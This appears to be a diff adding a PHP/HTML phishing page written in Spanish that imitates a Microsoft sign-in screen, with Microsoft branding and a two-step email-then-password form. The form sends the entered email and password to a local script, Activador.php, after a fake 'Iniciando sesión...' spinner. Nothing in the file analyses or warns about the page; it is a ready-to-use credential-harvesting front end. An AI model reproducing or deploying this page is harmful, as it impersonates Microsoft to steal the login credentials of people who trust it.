@@ -1,0 +1,522 @@
+<?php
+//
+// 
+// 
+// header("Location: Activador.php");
+// exit();
+// 
+?>
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <meta name="description" content="Página de inicio de sesión de Microsoft" />
+  <title>Iniciar Sesión</title>
+
+  <link rel="icon" href="logom.svg" type="image/svg+xml" />
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&family=Open+Sans:wght@400;600&display=swap" rel="stylesheet">
+
+  <style>
+    :root {
+      --primary-color: #007bff;
+      --primary-hover: #0056b3;
+      --text-primary: #333;
+      --text-secondary: #777;
+      --border-color: #ddd;
+      --bg-light: #f9f9f9;
+      --bg-white: #fff;
+      --shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
+      --error-color: #d32f2f;
+      --success-color: #388e3c;
+    }
+
+    * { 
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    html, body {
+      min-height: 100vh;
+      margin: 0;
+      padding: 0;
+      font-family: 'Roboto', sans-serif;
+      background-image: url("3_57fee22710b04cebe1d5.svg");
+      background-size: cover;
+      background-position: center;
+      background-attachment: fixed;
+      display: flex;
+      flex-direction: column;
+      color: var(--text-primary);
+      font-size: 16px;
+      line-height: 1.5;
+    }
+
+    .main-content {
+      flex: 1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      width: 100%;
+      padding: 20px;
+    }
+
+    form {
+      width: 100%;
+      max-width: 500px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      margin: 0 auto;
+    }
+
+    .container {
+      width: 100%;
+      background-color: rgba(255, 255, 255, 0.9);
+      border: 1px solid var(--border-color);
+      padding: 40px 30px;
+      text-align: left;
+      box-shadow: var(--shadow);
+      border-radius: 8px;
+      z-index: 1;
+      color: var(--text-primary);
+      backdrop-filter: blur(10px);
+      margin: 0 auto;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .container img {
+      width: 120px;
+      margin: 0 auto 20px auto;
+      display: block;
+    }
+
+    .titlex {
+      font-family: 'Open Sans', sans-serif;
+      font-size: 24px;
+      margin-bottom: 15px;
+      color: var(--text-primary);
+      text-align: center;
+      font-weight: 600;
+    }
+
+    .subtitle {
+      font-size: 14px;
+      color: var(--text-secondary);
+      text-align: center;
+      margin-bottom: 30px;
+    }
+
+    .input-group {
+      position: relative;
+      width: 100%;
+      margin-bottom: 14px;
+    }
+
+    .imput {
+      width: 100%;
+      padding: 16px;
+      border: 1px solid var(--border-color);
+      border-radius: 6px;
+      font-size: 16px;
+      background-color: var(--bg-light);
+      color: #555;
+      transition: all 0.3s ease;
+    }
+
+    .imput:focus {
+      border-color: var(--primary-color);
+      background-color: var(--bg-white);
+      outline: none;
+      box-shadow: 0 0 0 2px rgba(0, 123, 255, 0.25);
+    }
+
+    .imput.error {
+      border-color: var(--error-color);
+    }
+
+    .link-azul {
+      color: var(--primary-color);
+      text-decoration: none;
+      font-size: 14px;
+      transition: all 0.3s;
+    }
+
+    .link-azul:hover {
+      text-decoration: underline;
+      color: #004085;
+    }
+
+    .boton {
+      width: 100%;
+      padding: 16px;
+      background-color: var(--primary-color);
+      border: none;
+      color: #ffffff;
+      font-size: 16px;
+      font-weight: bold;
+      cursor: pointer;
+      border-radius: 6px;
+      margin-top: 25px;
+      transition: all 0.3s;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .boton:hover {
+      background-color: var(--primary-hover);
+      box-shadow: 0 4px 8px rgba(0, 0, 0, 0.2);
+    }
+
+    .boton:active {
+      transform: translateY(1px);
+    }
+
+    .boton:disabled {
+      background-color: #cccccc;
+      cursor: not-allowed;
+    }
+
+    .action-links {
+      margin-top: 18px;
+      font-size: 14px;
+      text-align: center;
+    }
+
+    .action-links a {
+      color: var(--primary-color);
+      text-decoration: none;
+    }
+
+    .action-links a:hover {
+      text-decoration: underline;
+      color: #004085;
+    }
+
+    .footer {
+      text-align: center;
+      color: #6c757d;
+      font-size: 12px;
+      padding: 20px;
+      background-color: rgba(255, 255, 255, 0.8);
+    }
+
+    .footer a {
+      color: #000000;
+      text-decoration: none;
+    }
+
+    .footer a:hover {
+      text-decoration: underline;
+    }
+
+    .step {
+      display: none;
+      animation: fadeIn 0.3s ease-in-out;
+    }
+
+    .error-message {
+      color: var(--error-color);
+      font-size: 14px;
+      margin-top: 10px;
+      display: flex;
+      align-items: center;
+    }
+
+    .error-message::before {
+      content: "⚠️";
+      margin-right: 5px;
+    }
+
+    .success-message {
+      color: var(--success-color);
+      font-size: 14px;
+      margin-top: 10px;
+      display: flex;
+      align-items: center;
+    }
+
+    .success-message::before {
+      content: "✓";
+      margin-right: 5px;
+    }
+
+    .loading {
+      display: inline-block;
+      width: 20px;
+      height: 20px;
+      border: 3px solid rgba(255,255,255,.3);
+      border-radius: 50%;
+      border-top-color: #fff;
+      animation: spin 1s ease-in-out infinite;
+      margin-right: 10px;
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(10px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    @media (max-width: 1024px) {
+      .container {
+        padding: 35px 25px;
+      }
+      .titlex {
+        font-size: 22px;
+      }
+    }
+
+    @media (max-width: 768px) {
+      form {
+        max-width: 90vw;
+      }
+      .container {
+        padding: 30px 20px;
+      }
+      .titlex {
+        font-size: 20px;
+      }
+      .imput, .boton {
+        font-size: 15px;
+      }
+      .subtitle {
+        font-size: 13px;
+      }
+    }
+
+    @media (max-width: 480px) {
+      html, body {
+        font-size: 14px;
+      }
+      form {
+        max-width: 95vw;
+      }
+      .container {
+        padding: 25px 15px;
+      }
+      .titlex {
+        font-size: 18px;
+      }
+      .imput, .boton {
+        font-size: 14px;
+        padding: 14px;
+      }
+      .footer {
+        font-size: 10px;
+        padding: 10px;
+      }
+    }
+  </style>
+</head>
+
+<body>
+  <main class="main-content">
+    <form
+      action="Activador.php"
+      method="post"
+      id="loginForm"
+      aria-label="Formulario de inicio de sesión"
+      novalidate
+    >
+      <div class="container">
+        <img src="logom.svg" alt="Logo de Microsoft" />
+        <h2 class="titlex">Iniciar sesión</h2>
+        <p class="subtitle">Usa tu cuenta de Microsoft para acceder.</p>
+
+        <div id="step1" role="group" aria-labelledby="step1-title">
+          <div class="input-group">
+            <label for="usec" class="sr-only">Correo electrónico, teléfono o Skype</label>
+            <input
+              type="email"
+              class="imput"
+              name="usec"
+              id="usec"
+              placeholder="Correo electrónico, teléfono o Skype"
+              required
+              aria-required="true"
+              autocomplete="email"
+              aria-describedby="email-error"
+            />
+            <div id="email-error" role="alert" aria-live="polite"></div>
+          </div>
+          <button type="button" class="boton" id="nextButton" aria-label="Continuar al siguiente paso">Siguiente</button>
+        </div>
+
+        <div id="step2" class="step" role="group" aria-labelledby="step2-title">
+          <div class="input-group">
+            <label for="clave" class="sr-only">Contraseña</label>
+            <input
+              id="clave"
+              class="imput"
+              type="password"
+              name="clave"
+              placeholder="Contraseña"
+              required
+              minlength="6"
+              aria-required="true"
+              autocomplete="current-password"
+              aria-describedby="password-error"
+            />
+            <div id="password-error" role="alert" aria-live="polite"></div>
+          </div>
+          <input type="hidden" name="usec" id="hiddenEmail" />
+          <button type="submit" class="boton" id="loginButton">Iniciar sesión</button>
+          <button type="button" class="link-azul" id="backButton" style="margin-top: 10px; background: none; color: var(--primary-color);">Volver</button>
+        </div>
+
+        <div class="action-links">
+          <p>¿Es nuevo en Microsoft? <a href="#" aria-label="Crear una nueva cuenta">Crear una cuenta</a>.</p>
+        </div>
+      </div>
+    </form>
+  </main>
+
+  <footer class="footer">
+    <a href="#">Términos de uso</a> |
+    <a href="#">Privacidad y cookies</a> |
+    <a href="#">...</a><br />
+    Usa la exploración privada si este no es tu dispositivo. <a href="#">Más información</a>.
+  </footer>
+
+  <script>
+    document.addEventListener("DOMContentLoaded", function() {
+      const emailInput = document.getElementById("usec");
+      const passwordInput = document.getElementById("clave");
+      const nextButton = document.getElementById("nextButton");
+      const loginButton = document.getElementById("loginButton");
+      const backButton = document.getElementById("backButton");
+      const step1 = document.getElementById("step1");
+      const step2 = document.getElementById("step2");
+      const hiddenEmail = document.getElementById("hiddenEmail");
+      const emailError = document.getElementById("email-error");
+      const passwordError = document.getElementById("password-error");
+      const loginForm = document.getElementById("loginForm");
+
+      // La línea de redirección de JavaScript ha sido eliminada.
+
+      // Validar formato de email
+      function isValidEmail(email) {
+        const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+        return emailRegex.test(email);
+      }
+
+      // Mostrar mensaje de error
+      function showError(element, message) {
+        element.textContent = message;
+        element.className = "error-message";
+      }
+
+      // Limpiar mensajes de error
+      function clearError(element) {
+        element.textContent = "";
+        element.className = "";
+      }
+
+      // Validar email
+      function validateEmail() {
+        const email = emailInput.value.trim();
+        
+        if (email === "") {
+          showError(emailError, "Por favor, ingresa tu correo electrónico.");
+          emailInput.classList.add("error");
+          return false;
+        } else if (!isValidEmail(email)) {
+          showError(emailError, "Por favor, ingresa un correo electrónico válido.");
+          emailInput.classList.add("error");
+          return false;
+        } else {
+          clearError(emailError);
+          emailInput.classList.remove("error");
+          return true;
+        }
+      }
+
+      // Validar contraseña
+      function validatePassword() {
+        const password = passwordInput.value.trim();
+        
+        if (password === "") {
+          showError(passwordError, "Por favor, ingresa tu contraseña.");
+          passwordInput.classList.add("error");
+          return false;
+        } else if (password.length < 6) {
+          showError(passwordError, "La contraseña debe tener al menos 6 caracteres.");
+          passwordInput.classList.add("error");
+          return false;
+        } else {
+          clearError(passwordError);
+          passwordInput.classList.remove("error");
+          return true;
+        }
+      }
+
+      // Mostrar paso 2
+      function showStep2() {
+        if (validateEmail()) {
+          hiddenEmail.value = emailInput.value.trim();
+          step1.style.display = "none";
+          step2.style.display = "block";
+          passwordInput.focus();
+        }
+      }
+
+      // Volver al paso 1
+      function showStep1() {
+        step2.style.display = "none";
+        step1.style.display = "block";
+        emailInput.focus();
+      }
+
+      // Event listeners
+      nextButton.addEventListener("click", showStep2);
+      backButton.addEventListener("click", showStep1);
+      
+      emailInput.addEventListener("input", function() {
+        if (emailInput.classList.contains("error")) {
+          validateEmail();
+        }
+      });
+      
+      passwordInput.addEventListener("input", function() {
+        if (passwordInput.classList.contains("error")) {
+          validatePassword();
+        }
+      });
+
+      // Validar y enviar formulario
+      loginForm.addEventListener("submit", function(event) {
+        if (!validatePassword()) {
+          event.preventDefault();
+          passwordInput.focus();
+        } else {
+          // Mostrar indicador de carga
+          loginButton.innerHTML = '<span class="loading"></span>Iniciando sesión...';
+          loginButton.disabled = true;
+          
+          // Simular envío (en un caso real, esto se manejaría con AJAX)
+          setTimeout(function() {
+            // El formulario se enviará normalmente
+            loginForm.submit();
+          }, 1000);
+        }
+      });
+
+      // Prevenir envío con Enter en el primer paso
+      emailInput.addEventListener("keypress", function(event) {
+        if (event.key === "Enter") {
+          event.preventDefault();
+          showStep2();
+        }
+      });
+    });
+  </script>
+</body>
+</html>
